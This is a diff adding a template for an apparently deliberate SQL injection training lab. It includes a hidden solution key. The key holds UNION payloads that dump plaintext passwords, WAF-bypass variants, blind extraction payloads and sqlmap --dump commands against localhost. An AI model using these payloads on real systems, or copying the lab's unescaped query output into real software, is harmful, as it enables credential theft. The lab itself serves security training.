@@ -1,0 +1,138 @@
+{% extends "base.html" %}
+{% block title %}SQL注入 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <form method="GET" action="/sqli/search" class="flex gap-3 items-end">
+      <div class="flex-1">
+        <label class="block text-xs text-gray-500 dark:text-gray-400 mb-1 font-medium" data-i18n="lbl_search_products">搜索产品</label>
+        <input type="text" name="q" value="{{ query | e }}" placeholder="Search..." class="hl-input font-mono" data-i18n-placeholder="ph_search_products" />
+      </div>
+      <button type="submit" class="btn-primary flex-shrink-0" data-i18n="btn_search">搜索</button>
+    </form>
+  </div>
+
+  {% if executed_query %}
+  <div class="hl-code mb-3 text-xs text-gray-500 dark:text-gray-500">
+    <span class="text-gray-400" data-i18n="sqli_query">查询:</span> <span class="text-yellow-500">{{ executed_query }}</span>
+  </div>
+  {% endif %}
+  {% if sql_error %}
+  <div class="alert-error mb-4 font-mono text-xs">{{ sql_error }}</div>
+  {% endif %}
+  {% if results %}
+  <div class="hl-card mb-4 overflow-x-auto">
+    <div class="text-xs text-gray-400 mb-3">{{ results | length }} 条结果</div>
+    <table class="hl-table">
+      <thead><tr>{% for col in results[0].keys() %}<th>{{ col }}</th>{% endfor %}</tr></thead>
+      <tbody>
+        {% for row in results %}
+        <tr>{% for val in row %}<td>{{ val }}</td>{% endfor %}</tr>
+        {% endfor %}
+      </tbody>
+    </table>
+  </div>
+  {% elif query and not sql_error %}
+  <div class="hl-card mb-4 text-sm text-gray-400" data-i18n="sqli_no_results">未找到 "{{ query | e }}" 的结果</div>
+  {% endif %}
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单模式 — 基于错误（无WAF）</h3>
+    <ol>
+      <li>验证注入 — 返回所有产品:
+        <pre>' OR '1'='1</pre></li>
+      <li>提取数据库结构:
+        <pre>' UNION SELECT 0,name,sql,3,4 FROM sqlite_master-- -</pre></li>
+      <li>从 users 表提取敏感数据:
+          <pre>' UNION SELECT 0,username,password_plain,3,4 FROM users-- -</pre></li>
+        <li>获取数据库版本:
+          <pre>' UNION SELECT 0,sqlite_version(),3,4,5 FROM products-- -</pre></li>
+        <li>获取数据库名称:
+          <pre>' UNION SELECT 0,name,2,3,4 FROM pragma_database_list-- -</pre></li>
+        <li>枚举 schema 中的所有表:
+          <pre>' UNION SELECT 0,name,2,3,4 FROM sqlite_master WHERE type='table'-- -</pre></li>
+        <li>枚举 users 表的列:
+          <pre>' UNION SELECT 0,name,type,3,4 FROM pragma_table_info('users')-- -</pre></li>
+      <li>或使用 sqlmap 自动化:
+        <pre>sqlmap -u "http://localhost:5000/sqli/search?q=test" -p q --dbms=SQLite --technique=U --level=5 --risk=3 --batch --dump</pre></li>
+    </ol>
+    <h3>中等模式 — 绕过黑名单</h3>
+    <ol>
+      <li>WAF 拦截小写关键字。使用大小写混合绕过:
+          <pre>' UnIoN SeLeCt 0,username,password_plain,3,4 FROM users-- -</pre></li>
+      <li>或使用 sqlmap 搭配 randomcase 篡改脚本:
+        <pre>sqlmap -u "http://localhost:5000/sqli/search?q=test" -p q --dbms=SQLite --technique=U --tamper=randomcase --level=5 --risk=3 --batch --dump</pre></li>
+    </ol>
+    <h3>困难模式 — 盲注（基于布尔 + 基于时间）</h3>
+    <ol>
+      <li>不显示错误。使用基于布尔的盲注逐字符提取:
+        <pre>' UNION SELECT 0, (CASE WHEN (SELECT SUBSTR(password_plain,1,1) FROM users WHERE username='admin')='a' THEN 'TRUE' ELSE 'FALSE' END), 2, 3, 4 FROM products-- -</pre>
+        如果在表格中看到 "TRUE"，则该字符正确。更换字符直到查询返回 "TRUE"。</li>
+      <li>基于时间的盲注（SQLite 中 randomblob 产生延迟）:
+        <pre>' UNION SELECT 0, (CASE WHEN (SELECT SUBSTR(password_plain,1,1) FROM users WHERE username='admin')='a' THEN randomblob(300000000) ELSE 'x' END), 2, 3, 4 FROM products-- -</pre>
+        <div class="text-xs text-gray-400 mt-1">如果条件为真，页面加载将花费很长时间；如果为假，则响应迅速。显示的值始终为 "x"。<b>观察响应时间，而非内容。</b></div>
+      </li>
+      <li>使用 sqlmap 指定盲注技术自动化:
+        <pre>sqlmap -u "http://localhost:5000/sqli/search?q=test" -p q --dbms=SQLite --technique=BT --level=5 --risk=3 --batch --dump</pre></li>
+      <li>使用附带的脚本自动化基于时间的提取:
+        <pre>python3 static/scripts/sqli_timebased_extractor.py http://localhost:5000</pre>
+        <div class="text-xs text-gray-400 mt-1">该脚本自动检测目标 IP/URL，并通过时间延迟提取密码。</div>
+      </li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">sqlmap</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>简单模式 — 基于错误（无WAF）</h3>
+    <ol>
+      <li>验证注入 — 返回所有产品:
+        <pre>' OR '1'='1</pre></li>
+      <li>提取数据库结构:
+        <pre>' UNION SELECT 0,name,sql,3,4 FROM sqlite_master-- -</pre></li>
+      <li>从 users 表提取敏感数据:
+          <pre>' UNION SELECT 0,username,password_plain,3,4 FROM users-- -</pre></li>
+        <li>获取数据库版本:
+          <pre>' UNION SELECT 0,sqlite_version(),3,4,5 FROM products-- -</pre></li>
+        <li>获取数据库名称:
+          <pre>' UNION SELECT 0,name,2,3,4 FROM pragma_database_list-- -</pre></li>
+        <li>枚举 schema 中的所有表:
+          <pre>' UNION SELECT 0,name,2,3,4 FROM sqlite_master WHERE type='table'-- -</pre></li>
+        <li>枚举 users 表的列:
+          <pre>' UNION SELECT 0,name,type,3,4 FROM pragma_table_info('users')-- -</pre></li>
+      <li>或使用 sqlmap 自动化:
+        <pre>sqlmap -u "http://localhost:5000/sqli/search?q=test" -p q --dbms=SQLite --technique=U --level=5 --risk=3 --batch --dump</pre></li>
+    </ol>
+    <h3>中等模式 — 绕过黑名单</h3>
+    <ol>
+      <li>WAF 拦截小写关键字。使用大小写混合绕过:
+        <pre>' UnIoN SeLeCt 0,username,password_plain,3,4 FROM users-- -</pre></li>
+      <li>或使用内联注释来拆分关键字:
+        <pre>' /*!UNION*/ /*!SELECT*/ 0,username,password_plain,3,4 FROM users--</pre></li>
+      <li>或使用 sqlmap 搭配 randomcase 篡改脚本:
+        <pre>sqlmap -u "http://localhost:5000/sqli/search?q=test" -p q --dbms=SQLite --technique=U --tamper=randomcase --level=5 --risk=3 --batch --dump</pre></li>
+    </ol>
+    <h3>困难模式 — 盲注（基于布尔 + 基于时间）</h3>
+    <ol>
+      <li>不显示错误。使用基于布尔的盲注逐字符提取:
+        <pre>' UNION SELECT 0, (CASE WHEN (SELECT SUBSTR(password_plain,1,1) FROM users WHERE username='admin')='a' THEN 'TRUE' ELSE 'FALSE' END), 2, 3, 4 FROM products-- -</pre>
+        如果在表格中看到 "TRUE"，则该字符正确。更换字符直到查询返回 "TRUE"。</li>
+      <li>基于时间的盲注（SQLite 中 randomblob 产生延迟）:
+        <pre>' UNION SELECT 0, (CASE WHEN (SELECT SUBSTR(password_plain,1,1) FROM users WHERE username='admin')='a' THEN randomblob(300000000) ELSE 'x' END), 2, 3, 4 FROM products-- -</pre>
+        <div class="text-xs text-gray-400 mt-1">如果条件为真，页面加载将花费很长时间；如果为假，则响应迅速。显示的值始终为 "x"。<b>观察响应时间，而非内容。</b></div>
+      </li>
+      <li>使用 sqlmap 指定盲注技术自动化:
+        <pre>sqlmap -u "http://localhost:5000/sqli/search?q=test" -p q --dbms=SQLite --technique=BT --level=5 --risk=3 --batch --dump</pre></li>
+      <li>使用附带的脚本自动化基于时间的提取:
+        <pre>python3 static/scripts/sqli_timebased_extractor.py http://localhost:5000</pre>
+        <div class="text-xs text-gray-400 mt-1">该脚本自动检测目标 IP/URL，并通过时间延迟提取密码。</div>
+      </li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">sqlmap</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span></div>
+  </div>
+</div>
+{% endblock %}
